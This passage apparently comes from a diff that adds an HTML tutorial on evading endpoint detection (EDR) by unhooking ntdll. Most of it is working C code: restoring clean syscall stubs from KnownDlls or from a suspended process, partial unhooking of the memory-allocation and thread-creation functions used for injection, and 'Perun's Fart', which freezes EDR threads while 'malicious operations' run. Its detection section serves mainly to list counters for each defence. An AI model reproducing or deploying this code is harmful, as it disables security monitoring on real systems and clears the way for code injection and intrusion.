+<span class="w">    </span><span class="k">typedef</span><span class="w"> </span><span class="n">NTSTATUS</span><span class="w"> </span><span class="p">(</span><span class="n">NTAPI</span><span class="w"> </span><span class="o">*</span><span class="n">pNtUnmapViewOfSection</span><span class="p">)(</span><span class="n">HANDLE</span><span class="p">,</span><span class="w"> </span><span class="n">PVOID</span><span class="p">);</span>
+<span class="w">    </span><span class="n">pNtUnmapViewOfSection</span><span class="w"> </span><span class="n">fUnmap</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">pNtUnmapViewOfSection</span><span class="p">)</span><span class="n">GetProcAddress</span><span class="p">(</span><span class="n">ntdll</span><span class="p">,</span><span class="w"> </span><span class="s">"NtUnmapViewOfSection"</span><span class="p">);</span>
+<span class="w">    </span><span class="n">fUnmap</span><span class="p">(</span><span class="n">GetCurrentProcess</span><span class="p">(),</span><span class="w"> </span><span class="n">cleanNtdll</span><span class="p">);</span>
+<span class="w">    </span><span class="n">CloseHandle</span><span class="p">(</span><span class="n">hSection</span><span class="p">);</span>
+
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">TRUE</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<h3 id="key-difference-from-disk-unhooking">Key difference from disk unhooking</h3>
+<p>The KnownDlls section is a <strong>mapped image</strong> (not a raw file), so section data is at <code>VirtualAddress</code> in both the clean and hooked copies. No PointerToRawData conversion needed.</p>
+<h3 id="advantages-over-disk-unhooking">Advantages over disk unhooking</h3>
+<table>
+<thead>
+<tr>
+<th></th>
+<th>Disk</th>
+<th>KnownDlls</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>File I/O</td>
+<td>Yes (<code>CreateFile</code>) - minifilter sees it</td>
+<td>No file I/O - uses kernel section object</td>
+</tr>
+<tr>
+<td>Detection via minifilter</td>
+<td>Easy</td>
+<td>Not visible to minifilter</td>
+</tr>
+<tr>
+<td>Need to convert file offset → RVA</td>
+<td>Yes</td>
+<td>No (both are mapped images)</td>
+</tr>
+</tbody>
+</table>
+<h2 id="unhooking-from-a-suspended-process">Unhooking from a Suspended Process</h2>
+<p>Create a new process in a suspended state and read its ntdll before the EDR hooks it.</p>
+<div class="highlight"><pre><span></span><code><span class="n">BOOL</span><span class="w"> </span><span class="nf">UnhookFromSuspendedProcess</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="c1">// 1. Create a suspended process (any process works)</span>
+<span class="w">    </span><span class="n">STARTUPINFOA</span><span class="w"> </span><span class="n">si</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="n">si</span><span class="p">)</span><span class="w"> </span><span class="p">};</span>
+<span class="w">    </span><span class="n">PROCESS_INFORMATION</span><span class="w"> </span><span class="n">pi</span><span class="p">;</span>
+<span class="w">    </span><span class="n">CreateProcessA</span><span class="p">(</span>
+<span class="w">        </span><span class="s">"C:</span><span class="se">\\</span><span class="s">Windows</span><span class="se">\\</span><span class="s">System32</span><span class="se">\\</span><span class="s">notepad.exe"</span><span class="p">,</span>
+<span class="w">        </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">FALSE</span><span class="p">,</span>
+<span class="w">        </span><span class="n">CREATE_SUSPENDED</span><span class="p">,</span><span class="w">    </span><span class="c1">// &lt;-- key: process is created but not running</span>
+<span class="w">        </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">si</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">pi</span>
+<span class="w">    </span><span class="p">);</span>
+
+<span class="w">    </span><span class="c1">// 2. The new process has ntdll mapped, but the EDR hasn't hooked it yet</span>
+<span class="w">    </span><span class="c1">//    (there's a timing window before the EDR's kernel APC runs)</span>
+<span class="w">    </span><span class="c1">//    ntdll loads at the SAME base address in every process on a given boot</span>
+<span class="w">    </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">hookedNtdll</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">GetModuleHandleA</span><span class="p">(</span><span class="s">"ntdll.dll"</span><span class="p">);</span>
+<span class="w">    </span><span class="c1">// This base is the same in the suspended process</span>
+
+<span class="w">    </span><span class="c1">// 3. Read ntdll's .text section from the suspended process</span>
+<span class="w">    </span><span class="n">PIMAGE_DOS_HEADER</span><span class="w"> </span><span class="n">dos</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">PIMAGE_DOS_HEADER</span><span class="p">)</span><span class="n">hookedNtdll</span><span class="p">;</span>
+<span class="w">    </span><span class="n">PIMAGE_NT_HEADERS</span><span class="w"> </span><span class="n">nt</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">PIMAGE_NT_HEADERS</span><span class="p">)(</span><span class="n">hookedNtdll</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">dos</span><span class="o">-&gt;</span><span class="n">e_lfanew</span><span class="p">);</span>
+<span class="w">    </span><span class="n">PIMAGE_SECTION_HEADER</span><span class="w"> </span><span class="n">sec</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">IMAGE_FIRST_SECTION</span><span class="p">(</span><span class="n">nt</span><span class="p">);</span>
+
+<span class="w">    </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="n">WORD</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="n">nt</span><span class="o">-&gt;</span><span class="n">FileHeader</span><span class="p">.</span><span class="n">NumberOfSections</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="o">++</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">memcmp</span><span class="p">(</span><span class="n">sec</span><span class="p">[</span><span class="n">i</span><span class="p">].</span><span class="n">Name</span><span class="p">,</span><span class="w"> </span><span class="s">".text"</span><span class="p">,</span><span class="w"> </span><span class="mi">5</span><span class="p">)</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="mi">0</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">            </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">hookedText</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">hookedNtdll</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">sec</span><span class="p">[</span><span class="n">i</span><span class="p">].</span><span class="n">VirtualAddress</span><span class="p">;</span>
+<span class="w">            </span><span class="n">DWORD</span><span class="w"> </span><span class="n">textSize</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">sec</span><span class="p">[</span><span class="n">i</span><span class="p">].</span><span class="n">Misc</span><span class="p">.</span><span class="n">VirtualSize</span><span class="p">;</span>
+
+<span class="w">            </span><span class="c1">// Allocate buffer for clean bytes</span>
+<span class="w">            </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">cleanText</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">malloc</span><span class="p">(</span><span class="n">textSize</span><span class="p">);</span>
+
+<span class="w">            </span><span class="c1">// Read the clean .text from the suspended process</span>
+<span class="w">            </span><span class="n">SIZE_T</span><span class="w"> </span><span class="n">bytesRead</span><span class="p">;</span>
+<span class="w">            </span><span class="n">ReadProcessMemory</span><span class="p">(</span>
+<span class="w">                </span><span class="n">pi</span><span class="p">.</span><span class="n">hProcess</span><span class="p">,</span>
+<span class="w">                </span><span class="n">hookedNtdll</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">sec</span><span class="p">[</span><span class="n">i</span><span class="p">].</span><span class="n">VirtualAddress</span><span class="p">,</span><span class="w">  </span><span class="c1">// same RVA, same base</span>
+<span class="w">                </span><span class="n">cleanText</span><span class="p">,</span>
+<span class="w">                </span><span class="n">textSize</span><span class="p">,</span>
+<span class="w">                </span><span class="o">&amp;</span><span class="n">bytesRead</span>
+<span class="w">            </span><span class="p">);</span>
+
+<span class="w">            </span><span class="c1">// 4. Overwrite our hooked copy</span>
+<span class="w">            </span><span class="n">DWORD</span><span class="w"> </span><span class="n">old</span><span class="p">;</span>
+<span class="w">            </span><span class="n">VirtualProtect</span><span class="p">(</span><span class="n">hookedText</span><span class="p">,</span><span class="w"> </span><span class="n">textSize</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_EXECUTE_READWRITE</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+<span class="w">            </span><span class="n">memcpy</span><span class="p">(</span><span class="n">hookedText</span><span class="p">,</span><span class="w"> </span><span class="n">cleanText</span><span class="p">,</span><span class="w"> </span><span class="n">textSize</span><span class="p">);</span>
+<span class="w">            </span><span class="n">VirtualProtect</span><span class="p">(</span><span class="n">hookedText</span><span class="p">,</span><span class="w"> </span><span class="n">textSize</span><span class="p">,</span><span class="w"> </span><span class="n">old</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+
+<span class="w">            </span><span class="n">free</span><span class="p">(</span><span class="n">cleanText</span><span class="p">);</span>
+<span class="w">            </span><span class="k">break</span><span class="p">;</span>
+<span class="w">        </span><span class="p">}</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="c1">// 5. Terminate the suspended process (we don't need it)</span>
+<span class="w">    </span><span class="n">TerminateProcess</span><span class="p">(</span><span class="n">pi</span><span class="p">.</span><span class="n">hProcess</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">);</span>
+<span class="w">    </span><span class="n">CloseHandle</span><span class="p">(</span><span class="n">pi</span><span class="p">.</span><span class="n">hProcess</span><span class="p">);</span>
+<span class="w">    </span><span class="n">CloseHandle</span><span class="p">(</span><span class="n">pi</span><span class="p">.</span><span class="n">hThread</span><span class="p">);</span>
+
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">TRUE</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<h3 id="timing-considerations">Timing considerations</h3>
+<p>Modern EDRs hook very early - sometimes before <code>CREATE_SUSPENDED</code> returns. If the EDR's kernel driver uses <code>PsSetCreateProcessNotifyRoutineEx</code> to inject its DLL via a kernel APC before the first user-mode instruction runs, the suspended process may already be hooked.</p>
+<p>Testing is required: some EDRs hook at <code>DLL_PROCESS_ATTACH</code> of their injected DLL (which runs during process init, potentially after <code>CREATE_SUSPENDED</code> returns), while others use kernel-mode APCs that complete before the call returns.</p>
+<h3 id="detection">Detection</h3>
+<ul>
+<li><code>CreateProcess</code> triggers the process creation kernel callback - the EDR sees it</li>
+<li><code>ReadProcessMemory</code> on ntdll in another process is suspicious telemetry</li>
+<li>Creating and immediately terminating a process is an anomalous pattern</li>
+</ul>
+<h2 id="partial-unhooking">Partial Unhooking</h2>
+<p>Instead of restoring the entire .text section, only restore the specific functions you need:</p>
+<div class="highlight"><pre><span></span><code><span class="kt">void</span><span class="w"> </span><span class="nf">UnhookSingleFunction</span><span class="p">(</span><span class="k">const</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="n">funcName</span><span class="p">,</span><span class="w"> </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">cleanNtdll</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">HMODULE</span><span class="w"> </span><span class="n">ntdll</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">GetModuleHandleA</span><span class="p">(</span><span class="s">"ntdll.dll"</span><span class="p">);</span>
+<span class="w">    </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">hookedFunc</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">GetProcAddress</span><span class="p">(</span><span class="n">ntdll</span><span class="p">,</span><span class="w"> </span><span class="n">funcName</span><span class="p">);</span>
+
+<span class="w">    </span><span class="c1">// Syscall stubs in ntdll are small - typically 20-30 bytes</span>
+<span class="w">    </span><span class="c1">// We only need to restore the first ~20 bytes (the hook overwrites 5-14 bytes)</span>
+
+<span class="w">    </span><span class="c1">// Find the same function in the clean copy by offset</span>
+<span class="w">    </span><span class="n">DWORD_PTR</span><span class="w"> </span><span class="n">offset</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">hookedFunc</span><span class="w"> </span><span class="o">-</span><span class="w"> </span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">ntdll</span><span class="p">;</span>
+<span class="w">    </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">cleanFunc</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">cleanNtdll</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">offset</span><span class="p">;</span>
+
+<span class="w">    </span><span class="n">DWORD</span><span class="w"> </span><span class="n">old</span><span class="p">;</span>
+<span class="w">    </span><span class="n">VirtualProtect</span><span class="p">(</span><span class="n">hookedFunc</span><span class="p">,</span><span class="w"> </span><span class="mi">20</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_EXECUTE_READWRITE</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+<span class="w">    </span><span class="n">memcpy</span><span class="p">(</span><span class="n">hookedFunc</span><span class="p">,</span><span class="w"> </span><span class="n">cleanFunc</span><span class="p">,</span><span class="w"> </span><span class="mi">20</span><span class="p">);</span>
+<span class="w">    </span><span class="n">VirtualProtect</span><span class="p">(</span><span class="n">hookedFunc</span><span class="p">,</span><span class="w"> </span><span class="mi">20</span><span class="p">,</span><span class="w"> </span><span class="n">old</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+<span class="p">}</span>
+
+<span class="c1">// Usage: only unhook what you need</span>
+<span class="n">UnhookSingleFunction</span><span class="p">(</span><span class="s">"NtAllocateVirtualMemory"</span><span class="p">,</span><span class="w"> </span><span class="n">cleanNtdll</span><span class="p">);</span>
+<span class="n">UnhookSingleFunction</span><span class="p">(</span><span class="s">"NtProtectVirtualMemory"</span><span class="p">,</span><span class="w"> </span><span class="n">cleanNtdll</span><span class="p">);</span>
+<span class="n">UnhookSingleFunction</span><span class="p">(</span><span class="s">"NtWriteVirtualMemory"</span><span class="p">,</span><span class="w"> </span><span class="n">cleanNtdll</span><span class="p">);</span>
+<span class="n">UnhookSingleFunction</span><span class="p">(</span><span class="s">"NtCreateThreadEx"</span><span class="p">,</span><span class="w"> </span><span class="n">cleanNtdll</span><span class="p">);</span>
+</code></pre></div>
+
+<h3 id="why-partial-unhooking-is-stealthier">Why partial unhooking is stealthier</h3>
+<ul>
+<li>Smaller memory change - less likely to be caught by periodic integrity checks</li>
+<li>EDR's hooks on non-security functions remain intact - the EDR doesn't notice most of its hooks were removed</li>
+<li>Faster - only a few <code>memcpy</code> calls instead of a large section copy</li>
+</ul>
+<h3 id="drawback">Drawback</h3>
+<p>You must know exactly which functions you'll call. If you miss one, it goes through the EDR handler. In practice, most loaders use a small set of well-known functions.</p>
+<h2 id="peruns-fart">Perun's Fart</h2>
+<p>A technique that suspends all EDR threads before unhooking, preventing the EDR from detecting the unhook in real-time.</p>
+<h3 id="the-problem-with-regular-unhooking">The problem with regular unhooking</h3>
+<div class="highlight"><pre><span></span><code>Normal unhooking timeline:
+  T=0  Your code calls VirtualProtect on ntdll .text
+  T=1  EDR's hook on VirtualProtect fires - EDR logs "ntdll being made writable"
+  T=2  Your code copies clean bytes
+  T=3  EDR's integrity check thread wakes up - sees hooks are gone
+  T=4  EDR alerts: "hooks removed from ntdll"
+</code></pre></div>
+
+<h3 id="peruns-fart-approach">Perun's Fart approach</h3>
+<div class="highlight"><pre><span></span><code>Perun's Fart timeline:
+  T=0  Enumerate all threads in the process
+  T=1  Identify EDR's threads (they belong to the EDR DLL)
+  T=2  Suspend all EDR threads
+  T=3  Unhook ntdll (nobody watching - EDR threads are frozen)
+  T=4  Perform malicious operations (injection, etc.)
+  T=5  Re-hook ntdll (put the hooks back)
+  T=6  Resume EDR threads
+  T=7  EDR wakes up - hooks are intact - nothing suspicious detected
+</code></pre></div>
+
+<div class="highlight"><pre><span></span><code><span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;windows.h&gt;</span>
+<span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;tlhelp32.h&gt;</span>
+
+<span class="kt">void</span><span class="w"> </span><span class="nf">PerunsFart</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="c1">// 1. Find the EDR DLL's address range</span>
+<span class="w">    </span><span class="n">HMODULE</span><span class="w"> </span><span class="n">hEdrDll</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">GetModuleHandleA</span><span class="p">(</span><span class="s">"edrhook.dll"</span><span class="p">);</span><span class="w">  </span><span class="c1">// EDR's DLL name varies</span>
+<span class="w">    </span><span class="n">MODULEINFO</span><span class="w"> </span><span class="n">modInfo</span><span class="p">;</span>
+<span class="w">    </span><span class="n">GetModuleInformation</span><span class="p">(</span><span class="n">GetCurrentProcess</span><span class="p">(),</span><span class="w"> </span><span class="n">hEdrDll</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">modInfo</span><span class="p">,</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="n">modInfo</span><span class="p">));</span>
+<span class="w">    </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">edrBase</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">modInfo</span><span class="p">.</span><span class="n">lpBaseOfDll</span><span class="p">;</span>
+<span class="w">    </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">edrEnd</span><span class="w">  </span><span class="o">=</span><span class="w"> </span><span class="n">edrBase</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">modInfo</span><span class="p">.</span><span class="n">SizeOfImage</span><span class="p">;</span>
+
+<span class="w">    </span><span class="c1">// 2. Enumerate all threads in our process</span>
+<span class="w">    </span><span class="n">HANDLE</span><span class="w"> </span><span class="n">hSnap</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">CreateToolhelp32Snapshot</span><span class="p">(</span><span class="n">TH32CS_SNAPTHREAD</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">);</span>
+<span class="w">    </span><span class="n">THREADENTRY32</span><span class="w"> </span><span class="n">te</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="n">te</span><span class="p">)</span><span class="w"> </span><span class="p">};</span>
+<span class="w">    </span><span class="n">DWORD</span><span class="w"> </span><span class="n">myPid</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">GetCurrentProcessId</span><span class="p">();</span>
+<span class="w">    </span><span class="n">DWORD</span><span class="w"> </span><span class="n">myTid</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">GetCurrentThreadId</span><span class="p">();</span>
+
+<span class="w">    </span><span class="n">HANDLE</span><span class="w"> </span><span class="n">suspendedThreads</span><span class="p">[</span><span class="mi">256</span><span class="p">];</span>
+<span class="w">    </span><span class="kt">int</span><span class="w"> </span><span class="n">count</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span>
+
+<span class="w">    </span><span class="n">Thread32First</span><span class="p">(</span><span class="n">hSnap</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">te</span><span class="p">);</span>
+<span class="w">    </span><span class="k">do</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">te</span><span class="p">.</span><span class="n">th32OwnerProcessID</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">myPid</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="n">te</span><span class="p">.</span><span class="n">th32ThreadID</span><span class="w"> </span><span class="o">!=</span><span class="w"> </span><span class="n">myTid</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">            </span><span class="n">HANDLE</span><span class="w"> </span><span class="n">hThread</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">OpenThread</span><span class="p">(</span>
+<span class="w">                </span><span class="n">THREAD_SUSPEND_RESUME</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">THREAD_GET_CONTEXT</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">THREAD_QUERY_INFORMATION</span><span class="p">,</span>
+<span class="w">                </span><span class="n">FALSE</span><span class="p">,</span><span class="w"> </span><span class="n">te</span><span class="p">.</span><span class="n">th32ThreadID</span>
+<span class="w">            </span><span class="p">);</span>
+<span class="w">            </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">hThread</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">                </span><span class="c1">// 3. Check if thread's instruction pointer is inside the EDR DLL</span>
+<span class="w">                </span><span class="n">CONTEXT</span><span class="w"> </span><span class="n">ctx</span><span class="p">;</span>
+<span class="w">                </span><span class="n">ctx</span><span class="p">.</span><span class="n">ContextFlags</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">CONTEXT_CONTROL</span><span class="p">;</span>
+<span class="w">                </span><span class="n">SuspendThread</span><span class="p">(</span><span class="n">hThread</span><span class="p">);</span>
+<span class="w">                </span><span class="n">GetThreadContext</span><span class="p">(</span><span class="n">hThread</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">ctx</span><span class="p">);</span>
+
+<span class="w">                </span><span class="c1">// If RIP is within EDR's address range, keep it suspended</span>
+<span class="w">                </span><span class="k">if</span><span class="w"> </span><span class="p">((</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">ctx</span><span class="p">.</span><span class="n">Rip</span><span class="w"> </span><span class="o">&gt;=</span><span class="w"> </span><span class="n">edrBase</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="p">(</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">ctx</span><span class="p">.</span><span class="n">Rip</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="n">edrEnd</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">                    </span><span class="n">suspendedThreads</span><span class="p">[</span><span class="n">count</span><span class="o">++</span><span class="p">]</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">hThread</span><span class="p">;</span>
+<span class="w">                </span><span class="p">}</span><span class="w"> </span><span class="k">else</span><span class="w"> </span><span class="p">{</span>
+<span class="w">                    </span><span class="n">ResumeThread</span><span class="p">(</span><span class="n">hThread</span><span class="p">);</span>
+<span class="w">                    </span><span class="n">CloseHandle</span><span class="p">(</span><span class="n">hThread</span><span class="p">);</span>
+<span class="w">                </span><span class="p">}</span>
+<span class="w">            </span><span class="p">}</span>
+<span class="w">        </span><span class="p">}</span>
+<span class="w">    </span><span class="p">}</span><span class="w"> </span><span class="k">while</span><span class="w"> </span><span class="p">(</span><span class="n">Thread32Next</span><span class="p">(</span><span class="n">hSnap</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">te</span><span class="p">));</span>
+<span class="w">    </span><span class="n">CloseHandle</span><span class="p">(</span><span class="n">hSnap</span><span class="p">);</span>
+
+<span class="w">    </span><span class="c1">// 4. EDR threads are frozen - unhook ntdll</span>
+<span class="w">    </span><span class="n">UnhookNtdllFromDisk</span><span class="p">();</span><span class="w">  </span><span class="c1">// or KnownDlls, etc.</span>
+
+<span class="w">    </span><span class="c1">// 5. Perform your operations (injection, shellcode, etc.)</span>
+<span class="w">    </span><span class="c1">// ... malicious operations here ...</span>
+
+<span class="w">    </span><span class="c1">// 6. Re-hook ntdll (put EDR's hooks back) - optional</span>
+<span class="w">    </span><span class="c1">//    Read the currently loaded (hooked) ntdll from another process</span>
+<span class="w">    </span><span class="c1">//    or save the hooked bytes before unhooking</span>
+
+<span class="w">    </span><span class="c1">// 7. Resume EDR threads</span>
+<span class="w">    </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kt">int</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="n">count</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="o">++</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">ResumeThread</span><span class="p">(</span><span class="n">suspendedThreads</span><span class="p">[</span><span class="n">i</span><span class="p">]);</span>
+<span class="w">        </span><span class="n">CloseHandle</span><span class="p">(</span><span class="n">suspendedThreads</span><span class="p">[</span><span class="n">i</span><span class="p">]);</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<h3 id="practical-considerations">Practical considerations</h3>
+<ul>
+<li><strong>Identifying EDR threads</strong>: check if the thread's start address or current RIP falls within the EDR's DLL. Some EDR threads run from system DLLs (thread pool), making identification harder.</li>
+<li><strong>Re-hooking</strong>: to fully hide the unhook, you need to restore the hooks after your operations. Save the hooked bytes before overwriting them, and put them back before resuming EDR threads.</li>
+<li><strong>Timing</strong>: the window between suspend and resume must be short. An EDR that uses heartbeats to its cloud backend might flag a gap in communication.</li>
+</ul>
+<h2 id="how-edrs-detect-unhooking">How EDRs Detect Unhooking</h2>
+<h3 id="periodic-integrity-checks">Periodic integrity checks</h3>
+<p>Some EDRs periodically compare the in-memory ntdll .text section against a known-good copy:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// EDR's integrity check thread (simplified)</span>
+<span class="kt">void</span><span class="w"> </span><span class="nf">IntegrityCheckLoop</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">originalBytes</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">SaveOriginalNtdllBytes</span><span class="p">();</span><span class="w"> </span><span class="c1">// saved at hook time</span>
+
+<span class="w">    </span><span class="k">while</span><span class="w"> </span><span class="p">(</span><span class="n">TRUE</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="n">Sleep</span><span class="p">(</span><span class="mi">5000</span><span class="p">);</span><span class="w">  </span><span class="c1">// check every 5 seconds</span>
+
+<span class="w">        </span><span class="n">BYTE</span><span class="w"> </span><span class="o">*</span><span class="n">currentNtdll</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">GetModuleHandle</span><span class="p">(</span><span class="s">"ntdll.dll"</span><span class="p">);</span>
+<span class="w">        </span><span class="c1">// Compare saved hooks against current state</span>
+<span class="w">        </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="n">each</span><span class="w"> </span><span class="n">hooked</span><span class="w"> </span><span class="n">function</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">            </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">memcmp</span><span class="p">(</span><span class="n">currentHook</span><span class="p">,</span><span class="w"> </span><span class="n">savedHook</span><span class="p">,</span><span class="w"> </span><span class="n">hookSize</span><span class="p">)</span><span class="w"> </span><span class="o">!=</span><span class="w"> </span><span class="mi">0</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">                </span><span class="n">AlertTampering</span><span class="p">(</span><span class="s">"ntdll hooks removed!"</span><span class="p">);</span>
+<span class="w">            </span><span class="p">}</span>
+<span class="w">        </span><span class="p">}</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<p><strong>Counter</strong>: Perun's Fart (suspend the integrity check thread), or time your unhooking between checks.</p>
+<h3 id="virtualprotect-monitoring">VirtualProtect monitoring</h3>
+<p>The EDR hooks <code>NtProtectVirtualMemory</code>. When you call <code>VirtualProtect</code> on ntdll's .text section, the hook handler fires <em>before</em> the protection change happens:</p>
+<div class="highlight"><pre><span></span><code>Your code: VirtualProtect(ntdll_text, PAGE_READWRITE)
+  → EDR hook fires: "ntdll code section being made writable? ALERT"
+</code></pre></div>
+
+<p><strong>Counter</strong>: Use a direct syscall for <code>NtProtectVirtualMemory</code> - the hook doesn't fire. But then you need the SSN without calling hooked functions... chicken-and-egg.</p>
+<p><strong>Solution</strong>: Use Hell's Gate / Halo's Gate to resolve the SSN from the hooked ntdll (the SSN bytes are usually still visible even in hooked functions), then make the direct syscall.</p>
+<h3 id="kernel-mode-etw-events">Kernel-mode ETW events</h3>
+<p>The Threat Intelligence ETW provider can detect <code>NtProtectVirtualMemory</code> calls that target ntdll's code section, regardless of user-mode hooks.</p>
